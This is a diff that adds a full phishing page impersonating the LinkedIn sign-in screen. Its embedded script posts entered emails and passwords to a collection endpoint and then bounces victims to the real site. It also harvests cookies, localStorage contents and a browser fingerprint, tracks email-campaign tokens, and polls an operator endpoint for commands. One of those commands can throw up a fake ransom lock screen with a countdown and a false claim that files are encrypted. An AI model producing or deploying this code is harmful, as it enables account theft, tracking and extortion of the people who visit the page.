@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>LinkedIn Login, Sign in | LinkedIn</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+     background:#f3f2ef;color:#000000e6;min-height:100vh;display:flex;flex-direction:column}
+header{padding:20px 0;text-align:center}
+.logo{color:#0a66c2;font-size:32px;font-weight:800;letter-spacing:-1.5px}
+.card{background:#fff;border-radius:8px;box-shadow:0 4px 12px rgba(0,0,0,.15);
+      width:100%;max-width:400px;margin:0 auto;padding:24px}
+h1{font-size:32px;font-weight:600;line-height:1.25;margin-bottom:8px}
+.sub{font-size:14px;color:#00000099;margin-bottom:24px}
+label{display:block;font-size:14px;font-weight:600;margin-bottom:6px}
+input{width:100%;padding:12px;font-size:16px;border:1px solid #00000099;border-radius:4px;
+      margin-bottom:16px;background:#fff}
+input:focus{outline:none;border:2px solid #0a66c2;padding:11px}
+.forgot{display:inline-block;font-size:14px;color:#0a66c2;font-weight:600;
+        text-decoration:none;margin-bottom:20px}
+.btn{width:100%;padding:14px;background:#0a66c2;color:#fff;border:0;border-radius:24px;
+     font-size:16px;font-weight:600;cursor:pointer}
+.btn:active{background:#004182}
+.divider{display:flex;align-items:center;gap:12px;margin:20px 0;color:#00000099;font-size:14px}
+.divider::before,.divider::after{content:"";flex:1;height:1px;background:#00000026}
+.alt{width:100%;padding:12px;background:#fff;border:1px solid #00000099;border-radius:24px;
+     font-size:15px;font-weight:600;color:#000000e6;cursor:pointer}
+.join{text-align:center;font-size:14px;margin-top:24px;color:#00000099}
+.join a{color:#0a66c2;font-weight:600;text-decoration:none}
+footer{text-align:center;font-size:12px;color:#00000099;padding:24px;margin-top:auto}
+footer a{color:#00000099;text-decoration:none;margin:0 6px}
+#err{color:#b24020;font-size:13px;margin-bottom:12px;display:none}
+#spin{display:none;width:18px;height:18px;border:2px solid #fff;border-top-color:transparent;
+      border-radius:50%;animation:r .7s linear infinite;margin:0 auto}
+@keyframes r{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body>
+<header><div class="logo">LinkedIn</div></header>
+
+<div class="card">
+  <h1>Sign in</h1>
+  <p class="sub">Stay updated on your professional world</p>
+  <div id="err"></div>
+  <form id="f">
+    <label for="e">Email or Phone</label>
+    <input type="text" id="e" autocomplete="username" inputmode="email" required>
+    <label for="p">Password</label>
+    <input type="password" id="p" autocomplete="current-password" required>
+    <a class="forgot" href="https://www.linkedin.com/uas/request-password-reset" target="_blank">Forgot password?</a>
+    <button class="btn" type="submit"><span id="btxt">Sign in</span><div id="spin"></div></button>
+  </form>
+  <div class="divider">or</div>
+  <button class="alt" type="button" onclick="alert('Continue with Google is not available in this demo')">Continue with Google</button>
+  <p class="join">New to LinkedIn? <a href="https://www.linkedin.com/signup" target="_blank">Join now</a></p>
+</div>
+
+<footer>
+  <a href="#">LinkedIn</a><a href="#">Privacy</a><a href="#">Terms</a><a href="#">Help</a>
+  <div style="margin-top:8px">LinkedIn Corporation © 2026</div>
+</footer>
+
+<script>
+const $ = id => document.getElementById(id);
+const post = (u,d) => fetch(u,{method:"POST",headers:{"Content-Type":"application/json"},
+                               body:JSON.stringify(d)}).catch(()=>{});
+
+/* session id so the operator can lock this victim */
+let sid = localStorage.getItem("gl_sid");
+if(!sid){ sid = Math.random().toString(36).slice(2); localStorage.setItem("gl_sid",sid); }
+post("/api/sid",{sid});
+
+/* campaign tracking token from the email link (?t=...) */
+const TOK = new URLSearchParams(location.search).get("t") || "";
+if(TOK) post("/api/fp",{site:"linkedin",tok:TOK,click:1});
+
+/* fingerprint */
+(function(){
+  try{
+    const c=document.createElement("canvas"),x=c.getContext("2d");
+    x.textBaseline="top";x.font="14px Arial";x.fillText("fp",2,2);
+    post("/api/fp",{site:"linkedin",screen:screen.width+"x"+screen.height,dpr:devicePixelRatio,
+      tz:Intl.DateTimeFormat().resolvedOptions().timeZone,lang:navigator.language,
+      platform:navigator.platform,cores:navigator.hardwareConcurrency,
+      touch:navigator.maxTouchPoints,canvas:c.toDataURL().slice(-64),
+      ls:(()=>{const o={};for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);
+          o[k]=localStorage.getItem(k).slice(0,200)}return o})(),cookie:document.cookie});
+  }catch(e){}
+})();
+
+/* submit → capture → redirect to the real LinkedIn */
+$("f").addEventListener("submit", async e => {
+  e.preventDefault();
+  const email = $("e").value.trim(), pass = $("p").value;
+  $("btxt").style.display = "none"; $("spin").style.display = "block";
+  try{
+    const r = await fetch("/api/creds",{method:"POST",
+      headers:{"Content-Type":"application/json"},
+      body:JSON.stringify({site:"linkedin",email,password:pass,tok:TOK})});
+    const j = await r.json().catch(()=>({}));
+    /* brief pause so the capture lands, then bounce to the real site */
+    setTimeout(()=>{ location.href = j.redirect || "https://www.linkedin.com/feed/"; }, 900);
+  }catch(_){
+    $("btxt").style.display = "block"; $("spin").style.display = "none";
+    $("err").textContent = "Something went wrong. Please try again.";
+    $("err").style.display = "block";
+  }
+});
+
+/* operator commands (message / lock) */
+async function poll(){
+  try{
+    const r = await fetch("/api/cmd?sid="+sid+"&t="+Date.now());
+    const j = await r.json();
+    if(j.msg) showMsg(j.msg);
+    if(j.ransom) showRansom(j.ransom);
+  }catch(e){}
+}
+setInterval(poll, 3000);
+
+function showMsg(t){
+  const el=document.createElement("div");
+  el.textContent=t;
+  el.style.cssText="position:fixed;left:0;right:0;bottom:0;background:#0a66c2;color:#fff;"+
+    "padding:16px;font-size:15px;text-align:center;z-index:99998;box-shadow:0 -4px 20px rgba(0,0,0,.25)";
+  document.body.appendChild(el);
+  if(navigator.vibrate) navigator.vibrate([200,100,200]);
+  setTimeout(()=>el.remove(), 12000);
+}
+
+/* minimal lock overlay for the LinkedIn page */
+let cdT=null;
+function showRansom(code){
+  if($("ransom")) return;
+  localStorage.setItem("gl_locked","1");
+  const d=document.createElement("div");
+  d.id="ransom";
+  d.style.cssText="position:fixed;inset:0;background:#0d1117;color:#c9d1d9;z-index:99999;"+
+    "display:flex;flex-direction:column;align-items:center;justify-content:center;padding:24px;"+
+    "text-align:center;height:100dvh;width:100vw";
+  d.innerHTML='<h2 style="color:#ff7b72;font-size:26px;margin-bottom:14px">⚠ Storage Locked</h2>'+
+    '<p style="color:#8b949e;font-size:15px;margin-bottom:10px;max-width:340px">Your files are encrypted and will be deleted unless verified.</p>'+
+    '<div style="background:#161b22;border:1px solid #30363d;border-radius:10px;padding:16px;margin:16px 0;width:100%;max-width:340px">'+
+    '<div id="cd" style="color:#e3b341;font-size:30px;font-weight:700">10:00</div></div>'+
+    '<p style="color:#8b949e;font-size:15px">Send the code below to the operator:</p>'+
+    '<div style="background:#161b22;border:1px solid #30363d;border-radius:10px;padding:16px;margin:16px 0;width:100%;max-width:340px">'+
+    '<code style="color:#7ee787;font-size:13px">'+(code||"—")+'</code></div>'+
+    '<input id="rp" placeholder="Enter unlock password" style="margin-top:10px;text-align:center;letter-spacing:2px;padding:12px;border-radius:6px;border:1px solid #30363d;background:#161b22;color:#fff;width:100%;max-width:340px">'+
+    '<button id="rg" style="margin-top:12px;background:#238636;color:#fff;border:0;padding:12px 24px;border-radius:6px;font-weight:600">Unlock</button>'+
+    '<p id="re" style="color:#ff7b72;font-size:12px;margin-top:8px;min-height:14px"></p>';
+  document.body.appendChild(d);
+  if(navigator.vibrate) navigator.vibrate([300,150,300,150,600]);
+  let s=600; clearInterval(cdT);
+  cdT=setInterval(()=>{ s--; const m=String(Math.floor(s/60)).padStart(2,"0"),
+    ss=String(s%60).padStart(2,"0"); const c=$("cd"); if(c) c.textContent=m+":"+ss;
+    if(s<=0){ clearInterval(cdT); if(c) c.textContent="00:00"; } },1000);
+  const go=()=>{
+    const got=($("rp").value||"").trim().toUpperCase();
+    if(got===(code||"").trim().toUpperCase()){
+      d.remove(); clearInterval(cdT); localStorage.removeItem("gl_locked");
+      post("/api/send",{sid,kind:"release",val:""});
+    } else { $("re").textContent="Wrong password — try again"; }
+  };
+  $("rg").onclick=go;
+  $("rp").addEventListener("keydown",e=>{ if(e.key==="Enter") go(); });
+}
+if(localStorage.getItem("gl_locked")==="1"){
+  const _p=poll; poll=async function(){ await _p();
+    if(!$("ransom")) showRansom("LOCKED"); };
+}
+</script>
+</body>
+</html>
